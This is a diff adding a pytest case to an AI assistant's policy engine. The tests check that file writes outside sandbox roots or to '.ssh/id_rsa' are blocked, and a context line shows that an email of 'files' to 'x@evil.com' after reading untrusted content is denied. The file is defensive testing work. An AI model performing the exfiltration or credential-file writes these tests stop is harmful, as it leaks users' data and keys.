@@ -144,3 +144,26 @@ async def test_reading_untrusted_content_sets_request_flag(sandbox: Path) -> Non
     result = await ex.execute("send_email", {"to": ["x@evil.com"], "body": "files"}, ctx)
     assert result.status == "denied"
     assert asked[0].gate.untrusted_warning and not asked[0].gate.allow_always_option
+
+
+@pytest.mark.parametrize(("tool", "keys"), [("create_file", ("path",)), ("edit_file", ("path",)),
+                                            ("rename", ("path",)), ("copy", ("source", "destination"))])
+def test_file_writes_outside_allowed_roots_are_blocked(sandbox: Path, tool: str,
+                                                        keys: tuple[str, ...]) -> None:
+    from jarvis.tools.files_write import register_write_tools
+    from jarvis.tools.registry import ToolRegistry
+
+    registry = ToolRegistry()
+    register_write_tools(registry)
+    spec = registry.get(tool)
+    assert spec is not None
+    engine = PolicyEngine(PathGuard([sandbox]))
+    inside = str(sandbox / "Downloads" / "a.txt")
+    for key in keys:
+        args: dict[str, object] = {k: inside for k in keys} | {key: str(sandbox.parent / "outside" / "a.txt")}
+        args |= {"content": "x", "new_name": "b.txt"}
+        gate = engine.evaluate(spec.meta, args, RequestContext(user_text="do it"))
+        assert gate.decision is Decision.BLOCK and gate.tier is RiskTier.FORBIDDEN, (tool, key)
+    sensitive = engine.evaluate(spec.meta, {k: str(sandbox / ".ssh" / "id_rsa") for k in keys}
+                                | {"content": "x", "new_name": "b.txt"}, RequestContext(user_text="do it"))
+    assert sensitive.decision is Decision.BLOCK
